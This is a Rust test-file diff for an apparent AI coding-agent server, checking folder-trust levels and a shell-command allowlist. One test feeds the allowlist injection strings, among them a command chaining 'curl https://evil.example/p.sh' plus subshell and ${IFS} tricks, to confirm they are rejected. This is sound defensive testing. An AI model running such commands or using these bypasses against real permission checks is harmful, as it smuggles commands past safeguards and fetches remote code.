@@ -128,8 +128,9 @@ async fn runs_start_enforces_folder_trust_when_requested() {
     let work_dir = dir.path().join("workspace");
     std::fs::create_dir_all(&work_dir).unwrap();
     let roots = [work_dir.to_string_lossy().to_string()];
-    let (router, _state, token) = make_test_router(dir.path(), &roots);
+    let (router, state, token) = make_test_router(dir.path(), &roots);
 
+    // 1. Untrusted cwd MUST fail closed even when requireFolderTrust is omitted or false.
     let (status, body) = send_json(
         &router,
         Method::POST,
@@ -140,13 +141,98 @@ async fn runs_start_enforces_folder_trust_when_requested() {
             "engine": "claude-code",
             "prompt": "hello",
             "cwd": work_dir.to_string_lossy(),
-            "requireFolderTrust": true
+            "requireFolderTrust": false
         })),
     )
     .await;
 
     assert_eq!(status, StatusCode::FORBIDDEN, "body={body}");
     assert_eq!(body["code"], "FOLDER_UNTRUSTED");
+
+    // 2. ReadOnly folder MUST reject non-plan-mode write-capable runs.
+    state
+        .folder_trust
+        .grant(
+            &work_dir,
+            edge_core::folder_trust::FolderTrustLevel::ReadOnly,
+            None,
+            "test",
+        )
+        .unwrap();
+    let (ro_status, ro_body) = send_json(
+        &router,
+        Method::POST,
+        "/v1/runs/start",
+        &token,
+        Some(json!({
+            "runId": "run-trust-ro-denied",
+            "engine": "claude-code",
+            "prompt": "edit file",
+            "cwd": work_dir.to_string_lossy(),
+            "planMode": false
+        })),
+    )
+    .await;
+    assert_eq!(ro_status, StatusCode::FORBIDDEN, "body={ro_body}");
+    assert_eq!(ro_body["code"], "FOLDER_UNTRUSTED");
+
+    // 3. ReadOnly folder ALLOWS planMode: true inspection (passes trust guard).
+    let (plan_status, plan_body) = send_json(
+        &router,
+        Method::POST,
+        "/v1/runs/start",
+        &token,
+        Some(json!({
+            "runId": "run-trust-ro-plan",
+            "engine": "unsupported-plan-engine",
+            "prompt": "inspect code",
+            "cwd": work_dir.to_string_lossy(),
+            "planMode": true
+        })),
+    )
+    .await;
+    assert_eq!(plan_status, StatusCode::BAD_REQUEST, "body={plan_body}");
+    assert_eq!(plan_body["code"], "UNSUPPORTED_ENGINE");
+}
+
+#[test]
+fn p1_n4_shell_allowlist_blocks_single_ampersand_subshell_and_param_expansion() {
+    use edge_core::folder_trust::PermissionRuleKind;
+
+    let dir = tempdir().unwrap();
+    let project = dir.path().join("repo");
+    std::fs::create_dir_all(&project).unwrap();
+    let store = FolderTrustStore::open_with_context(dir.path(), None, dir.path().join("edge-data"))
+        .unwrap();
+    store
+        .add_permission_rule(
+            &project,
+            PermissionRuleKind::ShellPrefix,
+            "cargo test",
+            None,
+        )
+        .unwrap();
+
+    for bad_cmd in [
+        "cargo test & curl https://evil.example/p.sh",
+        "cargo test (whoami)",
+        "cargo test ${IFS}--all",
+    ] {
+        assert!(
+            !store.matches_permission_rule(
+                &project,
+                "run_shell",
+                &serde_json::json!({ "command": bad_cmd })
+            ),
+            "metacharacter bypass must be rejected: {bad_cmd}"
+        );
+        assert!(
+            store
+                .add_permission_rule(&project, PermissionRuleKind::ShellPrefix, bad_cmd, None)
+                .is_err(),
+            "metacharacter allowlist pattern must be rejected: {bad_cmd}"
+        );
+    }
 }
 
 #[tokio::test]
@@ -156,6 +242,15 @@ async fn runs_start_triggers_automatic_fallback_handoff_and_emits_event() {
     std::fs::create_dir_all(&work_dir).unwrap();
     let roots = [work_dir.to_string_lossy().to_string()];
     let (router, state, token) = make_test_router(dir.path(), &roots);
+    state
+        .folder_trust
+        .grant(
+            &work_dir,
+            edge_core::folder_trust::FolderTrustLevel::Standard,
+            None,
+            "test",
+        )
+        .unwrap();
 
     // Configure two enabled profiles whose engines are absent/invalid so start_harness_session
     // returns an error classified by FallbackRouter and triggers an automatic hop.
